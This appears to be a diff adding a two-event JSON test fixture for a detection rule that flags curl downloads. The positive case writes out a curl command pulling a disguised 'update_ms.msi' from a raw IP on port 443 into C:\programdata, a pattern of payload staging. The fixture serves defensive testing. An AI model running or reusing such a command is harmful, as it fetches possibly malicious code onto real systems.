@@ -1,0 +1,4 @@
+[
+  {"expect_match": true, "event": {"Image": "C:\\Windows\\System32\\curl.exe", "CommandLine": "curl.exe http://172.86.126.18:443/update_ms.msi -o C:\\programdata\\update_ms.msi"}},
+  {"expect_match": false, "event": {"Image": "C:\\Windows\\System32\\curl.exe", "CommandLine": "curl.exe https://downloads.example.org/tool.msi -o C:\\programdata\\tool.msi"}}
+]
